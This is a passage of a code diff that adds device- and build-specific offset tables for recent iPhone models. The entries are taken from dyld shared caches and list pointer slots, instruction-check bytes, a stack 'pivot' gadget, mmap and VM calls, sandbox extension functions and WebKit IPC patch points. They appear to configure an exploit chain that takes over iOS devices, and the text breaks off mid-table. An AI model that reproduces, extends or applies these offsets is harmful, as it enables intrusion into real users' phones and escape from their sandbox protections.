+      "retcap": { name: "retcap", slot: 0x1e84bb968n, target: 0x1d3896eecn, gates: [[0x0n, 0xa9be4ff4d503237fn], [0x8n, 0x910043fda9017bfdn], [0x10n, 0xf9400808aa0003f3n], [0x18n, 0xf9001260d63f091fn], [0x20n, 0xa8c24ff4a9417bfdn]], tail: {at: 0x28n, mask: 0xffffffffn, q: 0xd65f0fffn} },
+      "memset": { name: "memset", slot: 0x1e2e75a30n, target: 0x18c39d940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e2e75a20n, target: 0x18c39dfa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      "getgid": { name: "getgid", slot: 0x276d27660n, target: 0x23c54b31cn, gates: [[0x0n, 0xd4001001d28005f0n]] },
+      "mmap": { name: "mmap", slot: 0x1ef406478n, target: 0x23c544d8cn, gates: [[0x0n, 0xa9bd57f6d503237fn], [0x8n, 0xa9027bfda9014ff4n], [0x10n, 0xaa0403f5910083fdn], [0x18n, 0xaa0103f3aa0303f4n], [0x20n, 0xb4000053370800e3n], [0x28n, 0x528002c0370000d4n]] },
+      "machVmUpdate": { name: "machVmUpdate", slot: 0x269a9e9e0n, target: 0x23c55e06cn, gates: [[0x0n, 0x7103fc1f14002715n]], extra: [{addr: 0x23c567cc0n, q: 0xa9bb6ffcd503237fn}] },
+      "sandboxConsume": { name: "sandboxConsume", slot: 0x276d275c0n, target: 0x2caf95560n, gates: [[0x0n, 0xd10183ffd503237fn]] },
+      "sandboxIssueFile": { name: "sandboxIssueFile", slot: 0x276d275c8n, target: 0x2caf94e98n, gates: [[0x0n, 0x90000026aa0103e8n]] },
+      "sandboxRelease": { name: "sandboxRelease", slot: 0x276d275d8n, target: 0x2caf957ecn, gates: [[0x0n, 0xd100c3ffd503237fn]] },
+      "sandboxContainerPathForPid": { name: "sandboxContainerPathForPid", slot: 0x276d275b0n, target: 0x2caf954e4n, gates: [[0x0n, 0xd10143ffd503237fn]] },
+      "open": { name: "open", slot: 0x276d278f8n, target: 0x23c544758n, gates: [[0x0n, 0xd10083ffd503237fn]] },
+      "mkstempDprotected": { name: "mkstempDprotected", slot: 0x276d278f0n, target: 0x187e94574n, gates: [[0x0n, 0xd100c3ffd503237fn]] },
+      "fsetxattr": { name: "fsetxattr", slot: 0x276d27840n, target: 0x23c545a50n, gates: [[0x0n, 0xd4001001d2801db0n]] },
+      "fsetattrlist": { name: "fsetattrlist", slot: 0x276d27838n, target: 0x23c547bf0n, gates: [[0x0n, 0xd4001001d2801cb0n]] },
+      "pread": { name: "pread", slot: 0x1ef406340n, target: 0x23c53f1d8n, gates: [[0x0n, 0xd4001001d2801330n]] },
+      "close": { name: "close", slot: 0x276d27790n, target: 0x23c53f2d8n, gates: [[0x0n, 0xd4001001d28000d0n]] },
+      "fstat64": { name: "fstat64", slot: 0x1ef4062e0n, target: 0x23c53f3d4n, gates: [[0x0n, 0xd4001001d2802a70n]] },
+      "unlink": { name: "unlink", slot: 0x1ef4063e8n, target: 0x23c544490n, gates: [[0x0n, 0xa9bf7bfdd503237fn]] },
+      "writev": { name: "writev", slot: 0x276d279c8n, target: 0x23c5452c0n, gates: [[0x0n, 0xd4001001d2800f30n]] }
+    },
+    B2_LAYOUT: { CHUNK: 0x2000, P3: 0x680, P: 0x700, B: 0x780, Q: 0x800, P2: 0x900, STAGE: 0x1000, STAGE_LEN: 0x800, X8: 0x1800, X9: 0x1900, SCRATCH: 0x1c00, SCRATCH_LEN: 0x400 },
+    COREIPC_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1e5207470n, target: 0x1ac226a28n, gates: [[0x0n, 0xa9bd57f6d503237fn]] },
+      "da": { name: "da", slot: 0x1e22403d0n, target: 0x18407dc64n, gates: [[0x0n, 0xb40000c8f9400008n]] },
+      "memset": { name: "memset", slot: 0x1e2e75a30n, target: 0x18c39d940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e2e75a20n, target: 0x18c39dfa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      webkit: { name: "webkit", slot: null, target: null, data: [
+        { addr: 0x19cc34bb4n, hex: "082041391f05007161080054", what: "sendOutgoingMessages +0x48 gate" },
+        { addr: 0x19df7b224n, hex: "0884009108fddf081f050071a1190054", what: "sendMessageImpl m_isValid gate" },
+        { addr: 0x19df7b334n, hex: "1f0319eb40000054740300b6", what: "sendMessageImpl deque/qos dispatch condition" },
+        { addr: 0x19cc782f8n, hex: "e803002a420340b2030160b2", what: "sendSyncMessage qos optional engaged bit32" }
+      ] }
+    },
+    ERRNO_ADDR: 0x2758e06c8n,
+    FTRUNCATE: { name: "ftruncate", slot: 0x1ef4062f8n, target: 0x23c546354n, gates: [[0x0n, 0xd4001001d2801930n]] },
+    WEBPROCESS_GLOBAL: 0x1ebab1fd0n
+  };
+
+  /* A20_24A437_1903 -- iPhone19,3 cache; iPhone19,2 alias per offsets table
+   * Derived from dyld shared cache 24A437__iPhone19,3.
+   * Model(s): iPhone19,2, iPhone19,3.
+   * All slot/target/gate qwords are read from that cache; gates are the
+   * actual instruction qwords at the reference target offsets, and slots are
+   * IA/0/0 auth-rebase cells pointing at each target in the same image/segment.
+   */
+  var A20_24A437_1903 = {
+    SOURCE: "MEASURED from 24A437__iPhone19,3 dyld shared cache (iPhone19,3 cache; iPhone19,2 alias per offsets table); gates from actual bytes; slots IA/0/0 matched to reference image/segment; validated against offsets.json rows",
+    MODELS: ["iPhone19,2", "iPhone19,3"],
+    B2_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1ec1302d8n, target: 0x1ab4a7a18n, gates: [[0x0n, 0xa9bd57f6dac1a7fen]] },
+      "setter": { name: "setter", slot: 0x2d1fc8f58n, target: 0x2b34ccd08n, gates: [[0x0n, 0xf9400429f9400408n], [0x2cn, 0xa9432525a9432104n]], copies: [{slot: 0x2d1fc8f58n, target: 0x2b34ccd08n}, {slot: 0x2d1fc90b0n, target: 0x2b34ce194n}, {slot: 0x2d1fc9208n, target: 0x2b34cf5ecn}] },
+      "b2Primary": { name: "b2Primary", slot: 0x1e923da30n, target: 0x183e359c0n, gates: [[0x0n, 0xd100c3ffdac1a7fen], [0x10n, 0xf9400014910083fdn], [0x20n, 0x71000d1f321f0108n], [0x30n, 0xb4000068f9402288n]] },
+      "b2Alt": { name: "b2Alt", slot: 0x1e9240748n, target: 0x183f66b04n, gates: [[0x0n, 0xd100c3ffdac1a7fen], [0x10n, 0xf9400014910083fdn], [0x20n, 0x71000d1f321f0108n], [0x30n, 0xb4000068f9402288n]] },
+      "b2Backup": { name: "b2Backup", slot: 0x1e923c7d8n, target: 0x183c5aac4n, gates: [[0x0n, 0xa9be4ff4dac1a7fen], [0x10n, 0x39434408aa0003f3n], [0x20n, 0xb4000068f9402268n], [0x30n, 0xb4000040f9401660n]] },
+      "pivot": { name: "pivot", slot: 0x1eb6d8d50n, target: 0x1a34c6b6cn, gates: [[0x0n, 0xd61f087fa9400003n]] },
+      "retcap": { name: "retcap", slot: 0x1ef416ae8n, target: 0x1d1833c74n, gates: [[0x0n, 0xa9be4ff4dac1a7fen], [0x8n, 0x910043fda9017bfdn], [0x10n, 0xf9400808aa0003f3n], [0x18n, 0xf9001260d63f091fn], [0x20n, 0xa8c24ff4a9417bfdn]], tail: {at: 0x28n, mask: 0xffffffffn, q: 0x5520015fn} },
+      "memset": { name: "memset", slot: 0x1e9e71d78n, target: 0x18c0ee940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e9e71d68n, target: 0x18c0eefa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      "getgid": { name: "getgid", slot: 0x271868e40n, target: 0x235d51054n, gates: [[0x0n, 0xd4001001d28005f0n]] },
+      "mmap": { name: "mmap", slot: 0x1e87384b8n, target: 0x235d4ac78n, gates: [[0x0n, 0xa9bd57f6dac1a7fen], [0x8n, 0xa9027bfda9014ff4n], [0x10n, 0xaa0403f5910083fdn], [0x18n, 0xaa0103f3aa0303f4n], [0x20n, 0xb4000053370800e3n], [0x28n, 0x528002c0370000d4n]] },
+      "machVmUpdate": { name: "machVmUpdate", slot: 0x2720eaf78n, target: 0x235d63760n, gates: [[0x0n, 0x7103fc1f1400270fn]], extra: [{addr: 0x235d6d39cn, q: 0xa9bb6ffcdac1a7fen}] },
+      "sandboxConsume": { name: "sandboxConsume", slot: 0x271868ed8n, target: 0x2bf384560n, gates: [[0x0n, 0xd10183ffdac1a7fen]] },
+      "sandboxIssueFile": { name: "sandboxIssueFile", slot: 0x271868ee0n, target: 0x2bf383e98n, gates: [[0x0n, 0x90000026aa0103e8n]] },
+      "sandboxRelease": { name: "sandboxRelease", slot: 0x271868ef0n, target: 0x2bf3847ecn, gates: [[0x0n, 0xd100c3ffdac1a7fen]] },
+      "sandboxContainerPathForPid": { name: "sandboxContainerPathForPid", slot: 0x271868ec8n, target: 0x2bf3844e4n, gates: [[0x0n, 0xd10143ffdac1a7fen]] },
+      "open": { name: "open", slot: 0x271869148n, target: 0x235d4a668n, gates: [[0x0n, 0xd10083ffdac1a7fen]] },
+      "mkstempDprotected": { name: "mkstempDprotected", slot: 0x271869140n, target: 0x187d8b004n, gates: [[0x0n, 0xd100c3ffdac1a7fen]] },
+      "fsetxattr": { name: "fsetxattr", slot: 0x271869090n, target: 0x235d4b8ccn, gates: [[0x0n, 0xd4001001d2801db0n]] },
+      "fsetattrlist": { name: "fsetattrlist", slot: 0x271869088n, target: 0x235d4da20n, gates: [[0x0n, 0xd4001001d2801cb0n]] },
+      "pread": { name: "pread", slot: 0x1e8738380n, target: 0x235d451b4n, gates: [[0x0n, 0xd4001001d2801330n]] },
+      "close": { name: "close", slot: 0x271868fe0n, target: 0x235d452a8n, gates: [[0x0n, 0xd4001001d28000d0n]] },
+      "fstat64": { name: "fstat64", slot: 0x1e8738320n, target: 0x235d453a4n, gates: [[0x0n, 0xd4001001d2802a70n]] },
+      "unlink": { name: "unlink", slot: 0x1e8738428n, target: 0x235d4a3a0n, gates: [[0x0n, 0xa9bf7bfddac1a7fen]] },
+      "writev": { name: "writev", slot: 0x271869218n, target: 0x235d4b188n, gates: [[0x0n, 0xd4001001d2800f30n]] }
+    },
+    B2_LAYOUT: { CHUNK: 0x2000, P3: 0x680, P: 0x700, B: 0x780, Q: 0x800, P2: 0x900, STAGE: 0x1000, STAGE_LEN: 0x800, X8: 0x1800, X9: 0x1900, SCRATCH: 0x1c00, SCRATCH_LEN: 0x400 },
+    COREIPC_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1ec1302d8n, target: 0x1ab4a7a18n, gates: [[0x0n, 0xa9bd57f6dac1a7fen]] },
+      "da": { name: "da", slot: 0x1e924b0c0n, target: 0x1840f28b0n, gates: [[0x0n, 0xb40000c8f9400008n]] },
+      "memset": { name: "memset", slot: 0x1e9e71d78n, target: 0x18c0ee940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e9e71d68n, target: 0x18c0eefa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      webkit: { name: "webkit", slot: null, target: null, data: [
+        { addr: 0x19c487494n, hex: "082041391f05007161080054", what: "sendOutgoingMessages +0x48 gate" },
+        { addr: 0x19d77cb8cn, hex: "0884009108fddf081f05007161190054", what: "sendMessageImpl m_isValid gate" },
+        { addr: 0x19d77cc9cn, hex: "1f0319eb40000054740300b6", what: "sendMessageImpl deque/qos dispatch condition" },
+        { addr: 0x19c4c9688n, hex: "e803002a420340b2030160b2", what: "sendSyncMessage qos optional engaged bit32" }
+      ] }
+    },
+    ERRNO_ADDR: 0x27066c6c8n,
+    FTRUNCATE: { name: "ftruncate", slot: 0x1e8738338n, target: 0x235d4c1b0n, gates: [[0x0n, 0xd4001001d2801930n]] },
+    WEBPROCESS_GLOBAL: 0x1e4a6aaa0n
+  };
+
+  /* A20_24A446_1903 -- iPhone19,3 cache; verified identical on iPhone19,2 and iPhone19,7
+   * Derived from dyld shared cache 24A446__iPhone19,3.
+   * Model(s): iPhone19,2, iPhone19,3, iPhone19,7.
+   * All slot/target/gate qwords are read from that cache; gates are the
+   * actual instruction qwords at the reference target offsets, and slots are
+   * IA/0/0 auth-rebase cells pointing at each target in the same image/segment.
+   */
+  var A20_24A446_1903 = {
+    SOURCE: "MEASURED from 24A446__iPhone19,3 dyld shared cache (iPhone19,3 cache; verified identical on iPhone19,2 and iPhone19,7); gates from actual bytes; slots IA/0/0 matched to reference image/segment; validated against offsets.json rows",
+    MODELS: ["iPhone19,2", "iPhone19,3", "iPhone19,7"],
+    B2_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1ec130448n, target: 0x1ab4aba18n, gates: [[0x0n, 0xa9bd57f6dac1a7fen]] },
+      "setter": { name: "setter", slot: 0x2d1fc9128n, target: 0x2b34ccd08n, gates: [[0x0n, 0xf9400429f9400408n], [0x2cn, 0xa9432525a9432104n]], copies: [{slot: 0x2d1fc9128n, target: 0x2b34ccd08n}, {slot: 0x2d1fc9280n, target: 0x2b34ce194n}, {slot: 0x2d1fc93d8n, target: 0x2b34cf5ecn}] },
+      "b2Primary": { name: "b2Primary", slot: 0x1e923da30n, target: 0x183e359c0n, gates: [[0x0n, 0xd100c3ffdac1a7fen], [0x10n, 0xf9400014910083fdn], [0x20n, 0x71000d1f321f0108n], [0x30n, 0xb4000068f9402288n]] },
+      "b2Alt": { name: "b2Alt", slot: 0x1e9240748n, target: 0x183f66b04n, gates: [[0x0n, 0xd100c3ffdac1a7fen], [0x10n, 0xf9400014910083fdn], [0x20n, 0x71000d1f321f0108n], [0x30n, 0xb4000068f9402288n]] },
+      "b2Backup": { name: "b2Backup", slot: 0x1e923c7d8n, target: 0x183c5aac4n, gates: [[0x0n, 0xa9be4ff4dac1a7fen], [0x10n, 0x39434408aa0003f3n], [0x20n, 0xb4000068f9402268n], [0x30n, 0xb4000040f9401660n]] },
+      "pivot": { name: "pivot", slot: 0x1eb6d8da0n, target: 0x1a34c6bb8n, gates: [[0x0n, 0xd61f087fa9400003n]] },
+      "retcap": { name: "retcap", slot: 0x1ef416e48n, target: 0x1d1833c74n, gates: [[0x0n, 0xa9be4ff4dac1a7fen], [0x8n, 0x910043fda9017bfdn], [0x10n, 0xf9400808aa0003f3n], [0x18n, 0xf9001260d63f091fn], [0x20n, 0xa8c24ff4a9417bfdn]], tail: {at: 0x28n, mask: 0xffffffffn, q: 0x5520015fn} },
+      "memset": { name: "memset", slot: 0x1e9e71d88n, target: 0x18c0ee940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e9e71d78n, target: 0x18c0eefa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      "getgid": { name: "getgid", slot: 0x271868e30n, target: 0x235d51054n, gates: [[0x0n, 0xd4001001d28005f0n]] },
+      "mmap": { name: "mmap", slot: 0x1e87384b8n, target: 0x235d4ac78n, gates: [[0x0n, 0xa9bd57f6dac1a7fen], [0x8n, 0xa9027bfda9014ff4n], [0x10n, 0xaa0403f5910083fdn], [0x18n, 0xaa0103f3aa0303f4n], [0x20n, 0xb4000053370800e3n], [0x28n, 0x528002c0370000d4n]] },
+      "machVmUpdate": { name: "machVmUpdate", slot: 0x2720eaf78n, target: 0x235d63760n, gates: [[0x0n, 0x7103fc1f1400270fn]], extra: [{addr: 0x235d6d39cn, q: 0xa9bb6ffcdac1a7fen}] },
+      "sandboxConsume": { name: "sandboxConsume", slot: 0x271868ec8n, target: 0x2bf384560n, gates: [[0x0n, 0xd10183ffdac1a7fen]] },
+      "sandboxIssueFile": { name: "sandboxIssueFile", slot: 0x271868ed0n, target: 0x2bf383e98n, gates: [[0x0n, 0x90000026aa0103e8n]] },
+      "sandboxRelease": { name: "sandboxRelease", slot: 0x271868ee0n, target: 0x2bf3847ecn, gates: [[0x0n, 0xd100c3ffdac1a7fen]] },
+      "sandboxContainerPathForPid": { name: "sandboxContainerPathForPid", slot: 0x271868eb8n, target: 0x2bf3844e4n, gates: [[0x0n, 0xd10143ffdac1a7fen]] },
+      "open": { name: "open", slot: 0x271869138n, target: 0x235d4a668n, gates: [[0x0n, 0xd10083ffdac1a7fen]] },
+      "mkstempDprotected": { name: "mkstempDprotected", slot: 0x271869130n, target: 0x187d8b004n, gates: [[0x0n, 0xd100c3ffdac1a7fen]] },
+      "fsetxattr": { name: "fsetxattr", slot: 0x271869080n, target: 0x235d4b8ccn, gates: [[0x0n, 0xd4001001d2801db0n]] },
+      "fsetattrlist": { name: "fsetattrlist", slot: 0x271869078n, target: 0x235d4da20n, gates: [[0x0n, 0xd4001001d2801cb0n]] },
+      "pread": { name: "pread", slot: 0x1e8738380n, target: 0x235d451b4n, gates: [[0x0n, 0xd4001001d2801330n]] },
+      "close": { name: "close", slot: 0x271868fd0n, target: 0x235d452a8n, gates: [[0x0n, 0xd4001001d28000d0n]] },
+      "fstat64": { name: "fstat64", slot: 0x1e8738320n, target: 0x235d453a4n, gates: [[0x0n, 0xd4001001d2802a70n]] },
+      "unlink": { name: "unlink", slot: 0x1e8738428n, target: 0x235d4a3a0n, gates: [[0x0n, 0xa9bf7bfddac1a7fen]] },
+      "writev": { name: "writev", slot: 0x271869208n, target: 0x235d4b188n, gates: [[0x0n, 0xd4001001d2800f30n]] }
+    },
+    B2_LAYOUT: { CHUNK: 0x2000, P3: 0x680, P: 0x700, B: 0x780, Q: 0x800, P2: 0x900, STAGE: 0x1000, STAGE_LEN: 0x800, X8: 0x1800, X9: 0x1900, SCRATCH: 0x1c00, SCRATCH_LEN: 0x400 },
+    COREIPC_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1ec130448n, target: 0x1ab4aba18n, gates: [[0x0n, 0xa9bd57f6dac1a7fen]] },
+      "da": { name: "da", slot: 0x1e924b0c0n, target: 0x1840f28b0n, gates: [[0x0n, 0xb40000c8f9400008n]] },
+      "memset": { name: "memset", slot: 0x1e9e71d88n, target: 0x18c0ee940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e9e71d78n, target: 0x18c0eefa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      webkit: { name: "webkit", slot: null, target: null, data: [
+        { addr: 0x19c487494n, hex: "082041391f05007161080054", what: "sendOutgoingMessages +0x48 gate" },
+        { addr: 0x19d77cddcn, hex: "0884009108fddf081f05007161190054", what: "sendMessageImpl m_isValid gate" },
+        { addr: 0x19d77ceecn, hex: "1f0319eb40000054740300b6", what: "sendMessageImpl deque/qos dispatch condition" },
+        { addr: 0x19c4c9690n, hex: "e803002a420340b2030160b2", what: "sendSyncMessage qos optional engaged bit32" }
+      ] }
+    },
+    ERRNO_ADDR: 0x27066c6c8n,
+    FTRUNCATE: { name: "ftruncate", slot: 0x1e8738338n, target: 0x235d4c1b0n, gates: [[0x0n, 0xd4001001d2801930n]] },
+    WEBPROCESS_GLOBAL: 0x1e4a6aaa0n
+  };
+
+  /* A20_24A94425_1904 -- iPhone19,4 cache
+   * Derived from dyld shared cache 24A94425__iPhone19,4.
+   * Model(s): iPhone19,4.
+   * All slot/target/gate qwords are read from that cache; gates are the
+   * actual instruction qwords at the reference target offsets, and slots are
+   * IA/0/0 auth-rebase cells pointing at each target in the same image/segment.
+   */
+  var A20_24A94425_1904 = {
+    SOURCE: "MEASURED from 24A94425__iPhone19,4 dyld shared cache (iPhone19,4 cache); gates from actual bytes; slots IA/0/0 matched to reference image/segment; validated against offsets.json rows",
+    MODELS: ["iPhone19,4"],
+    B2_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1ec1084a8n, target: 0x1ab903a18n, gates: [[0x0n, 0xa9bd57f6dac1a7fen]] },
+      "setter": { name: "setter", slot: 0x2d2178008n, target: 0x2b3fafd08n, gates: [[0x0n, 0xf9400429f9400408n], [0x2cn, 0xa9432525a9432104n]], copies: [{slot: 0x2d2178008n, target: 0x2b3fafd08n}, {slot: 0x2d2178160n, target: 0x2b3fb1194n}, {slot: 0x2d21782b8n, target: 0x2b3fb25ecn}] },
+      "b2Primary": { name: "b2Primary", slot: 0x1e91d1c20n, target: 0x183e359c0n, gates: [[0x0n, 0xd100c3ffdac1a7fen], [0x10n, 0xf9400014910083fdn], [0x20n, 0x71000d1f321f0108n], [0x30n, 0xb4000068f9402288n]] },
+      "b2Alt": { name: "b2Alt", slot: 0x1e91d4938n, target: 0x183f66b04n, gates: [[0x0n, 0xd100c3ffdac1a7fen], [0x10n, 0xf9400014910083fdn], [0x20n, 0x71000d1f321f0108n], [0x30n, 0xb4000068f9402288n]] },
+      "b2Backup": { name: "b2Backup", slot: 0x1e91d09c8n, target: 0x183c5aac4n, gates: [[0x0n, 0xa9be4ff4dac1a7fen], [0x10n, 0x39434408aa0003f3n], [0x20n, 0xb4000068f9402268n], [0x30n, 0xb4000040f9401660n]] },
+      "pivot": { name: "pivot", slot: 0x1eb654e80n, target: 0x1a34d262cn, gates: [[0x0n, 0xd61f087fa9400003n]] },
+      "retcap": { name: "retcap", slot: 0x1ef412f68n, target: 0x1d1e7cc74n, gates: [[0x0n, 0xa9be4ff4dac1a7fen], [0x8n, 0x910043fda9017bfdn], [0x10n, 0xf9400808aa0003f3n], [0x18n, 0xf9001260d63f091fn], [0x20n, 0xa8c24ff4a9417bfdn]], tail: {at: 0x28n, mask: 0xffffffffn, q: 0x5520015fn} },
+      "memset": { name: "memset", slot: 0x1e9e13888n, target: 0x18c1e9940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e9e13878n, target: 0x18c1e9fa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      "getgid": { name: "getgid", slot: 0x2718e5170n, target: 0x23665f054n, gates: [[0x0n, 0xd4001001d28005f0n]] },
+      "mmap": { name: "mmap", slot: 0x1e86cfff8n, target: 0x236658c78n, gates: [[0x0n, 0xa9bd57f6dac1a7fen], [0x8n, 0xa9027bfda9014ff4n], [0x10n, 0xaa0403f5910083fdn], [0x18n, 0xaa0103f3aa0303f4n], [0x20n, 0xb4000053370800e3n], [0x28n, 0x528002c0370000d4n]] },
+      "machVmUpdate": { name: "machVmUpdate", slot: 0x27214f7c8n, target: 0x236671760n, gates: [[0x0n, 0x7103fc1f1400270fn]], extra: [{addr: 0x23667b39cn, q: 0xa9bb6ffcdac1a7fen}] },
+      "sandboxConsume": { name: "sandboxConsume", slot: 0x2718e5208n, target: 0x2bff2a560n, gates: [[0x0n, 0xd10183ffdac1a7fen]] },
+      "sandboxIssueFile": { name: "sandboxIssueFile", slot: 0x2718e5210n, target: 0x2bff29e98n, gates: [[0x0n, 0x90000026aa0103e8n]] },
+      "sandboxRelease": { name: "sandboxRelease", slot: 0x2718e5220n, target: 0x2bff2a7ecn, gates: [[0x0n, 0xd100c3ffdac1a7fen]] },
+      "sandboxContainerPathForPid": { name: "sandboxContainerPathForPid", slot: 0x2718e51f8n, target: 0x2bff2a4e4n, gates: [[0x0n, 0xd10143ffdac1a7fen]] },
+      "open": { name: "open", slot: 0x2718e5478n, target: 0x236658668n, gates: [[0x0n, 0xd10083ffdac1a7fen]] },
+      "mkstempDprotected": { name: "mkstempDprotected", slot: 0x2718e5470n, target: 0x187e35004n, gates: [[0x0n, 0xd100c3ffdac1a7fen]] },
+      "fsetxattr": { name: "fsetxattr", slot: 0x2718e53c0n, target: 0x2366598ccn, gates: [[0x0n, 0xd4001001d2801db0n]] },
+      "fsetattrlist": { name: "fsetattrlist", slot: 0x2718e53b8n, target: 0x23665ba20n, gates: [[0x0n, 0xd4001001d2801cb0n]] },
+      "pread": { name: "pread", slot: 0x1e86cfec0n, target: 0x2366531b4n, gates: [[0x0n, 0xd4001001d2801330n]] },
+      "close": { name: "close", slot: 0x2718e5310n, target: 0x2366532a8n, gates: [[0x0n, 0xd4001001d28000d0n]] },
+      "fstat64": { name: "fstat64", slot: 0x1e86cfe60n, target: 0x2366533a4n, gates: [[0x0n, 0xd4001001d2802a70n]] },
+      "unlink": { name: "unlink", slot: 0x1e86cff68n, target: 0x2366583a0n, gates: [[0x0n, 0xa9bf7bfddac1a7fen]] },
+      "writev": { name: "writev", slot: 0x2718e5548n, target: 0x236659188n, gates: [[0x0n, 0xd4001001d2800f30n]] }
+    },
+    B2_LAYOUT: { CHUNK: 0x2000, P3: 0x680, P: 0x700, B: 0x780, Q: 0x800, P2: 0x900, STAGE: 0x1000, STAGE_LEN: 0x800, X8: 0x1800, X9: 0x1900, SCRATCH: 0x1c00, SCRATCH_LEN: 0x400 },
+    COREIPC_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1ec1084a8n, target: 0x1ab903a18n, gates: [[0x0n, 0xa9bd57f6dac1a7fen]] },
+      "da": { name: "da", slot: 0x1e91df2b0n, target: 0x1840f28b0n, gates: [[0x0n, 0xb40000c8f9400008n]] },
+      "memset": { name: "memset", slot: 0x1e9e13888n, target: 0x18c1e9940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e9e13878n, target: 0x18c1e9fa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      webkit: { name: "webkit", slot: null, target: null, data: [
+        { addr: 0x19c60b8b4n, hex: "082041391f05007161080054", what: "sendOutgoingMessages +0x48 gate" },
+        { addr: 0x19d903b20n, hex: "0884009108fddf081f05007161190054", what: "sendMessageImpl m_isValid gate" },
+        { addr: 0x19d903c30n, hex: "1f0319eb40000054740300b6", what: "sendMessageImpl deque/qos dispatch condition" },
+        { addr: 0x19c64daacn, hex: "e803002a420340b2030160b2", what: "sendSyncMessage qos optional engaged bit32" }
+      ] }
+    },
+    ERRNO_ADDR: 0x2706d46c8n,
+    FTRUNCATE: { name: "ftruncate", slot: 0x1e86cfe78n, target: 0x23665a1b0n, gates: [[0x0n, 0xd4001001d2801930n]] },
+    WEBPROCESS_GLOBAL: 0x1e4a6db50n
+  };
+
+  /* A20_24B156_1903 -- iPhone19,3 cache; shared A20 24B156 restore image (models 19,2/19,3/19,7)
+   * Derived from dyld shared cache 24B156__iPhone19,3.
+   * Model(s): iPhone19,2, iPhone19,3, iPhone19,7.
+   * All slot/target/gate qwords are read from that cache; gates are the
+   * actual instruction qwords at the reference target offsets, and slots are
+   * IA/0/0 auth-rebase cells pointing at each target in the same image/segment.
+   */
+  var A20_24B156_1903 = {
+    SOURCE: "MEASURED from 24B156__iPhone19,3 dyld shared cache (all three model caches iPhone19,2/19,3/19,7 derived and found identical); gates from actual bytes; slots IA/0/0 matched to reference image/segment; validated against offsets.json rows",
+    MODELS: ["iPhone19,2", "iPhone19,3", "iPhone19,7"],
+    B2_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1e52174b0n, target: 0x1ab8954fcn, gates: [[0x0n, 0xa9bd57f6dac1a7fen]] },
+      "setter": { name: "setter", slot: 0x2d521a158n, target: 0x2bb036a94n, gates: [[0x0n, 0xf9400429f9400408n], [0x2cn, 0xa9432525a9432104n]], copies: [{slot: 0x2d521a158n, target: 0x2bb036a94n}, {slot: 0x2d521a000n, target: 0x2bb037e44n}, {slot: 0x2d5219ea8n, target: 0x2bb0391c0n}] },
+      "b2Primary": { name: "b2Primary", slot: 0x1e223e178n, target: 0x183d206e4n, gates: [[0x0n, 0xd100c3ffdac1a7fen], [0x10n, 0xf9400014910083fdn], [0x20n, 0x71000d1f321f0108n], [0x30n, 0xb4000068f9402288n]] },
+      "b2Alt": { name: "b2Alt", slot: 0x1e223e228n, target: 0x183e52814n, gates: [[0x0n, 0xd100c3ffdac1a7fen], [0x10n, 0xf9400014910083fdn], [0x20n, 0x71000d1f321f0108n], [0x30n, 0xb4000068f9402288n]] },
+      "b2Backup": { name: "b2Backup", slot: 0x1e2249078n, target: 0x183b44630n, gates: [[0x0n, 0xa9be4ff4dac1a7fen], [0x10n, 0x39434408aa0003f3n], [0x20n, 0xb4000068f9402268n], [0x30n, 0xb4000040f9401660n]] },
+      "pivot": { name: "pivot", slot: 0x1e46e9b58n, target: 0x1a345c6a8n, gates: [[0x0n, 0xd61f087fa9400003n]] },
+      "retcap": { name: "retcap", slot: 0x1e84cb9a0n, target: 0x1d24c7e70n, gates: [[0x0n, 0xa9be4ff4dac1a7fen], [0x8n, 0x910043fda9017bfdn], [0x10n, 0xf9400808aa0003f3n], [0x18n, 0xf9001260d63f091fn], [0x20n, 0xa8c24ff4a9417bfdn]], tail: {at: 0x28n, mask: 0xffffffffn, q: 0x5520015fn} },
+      "memset": { name: "memset", slot: 0x1e2e862b0n, target: 0x18c107940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e2e862a0n, target: 0x18c107fa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      "getgid": { name: "getgid", slot: 0x2775697c0n, target: 0x239af3054n, gates: [[0x0n, 0xd4001001d28005f0n]] },
